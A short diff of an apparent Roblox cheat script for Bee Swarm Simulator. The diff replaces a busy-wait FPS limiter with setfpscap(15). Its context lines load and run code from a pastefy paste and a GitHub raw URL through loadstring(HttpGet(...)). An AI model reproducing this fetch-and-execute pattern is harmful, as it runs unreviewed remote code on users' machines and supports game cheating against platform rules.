@@ -953,16 +953,7 @@ for k, v in pairs(getgenv().Settings) do
 end
 
 task.spawn(function()
-    local TARGET_FPS = 15
-    local frameInterval = 1 / TARGET_FPS
-    local lastFrame = os.clock()
-
-    RunService.RenderStepped:Connect(function()
-        while (os.clock() - lastFrame) < frameInterval do
-            -- Chờ đủ thời gian trước khi render khung hình tiếp theo
-        end
-        lastFrame = os.clock()
-    end)
+    setfpscap(15)
     pcall(function() loadstring(game:HttpGet("https://pastefy.app/hS5a5FXr/raw"))() end)
     pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/1toop/bss/refs/heads/main/pot.lua"))() end)
 end)
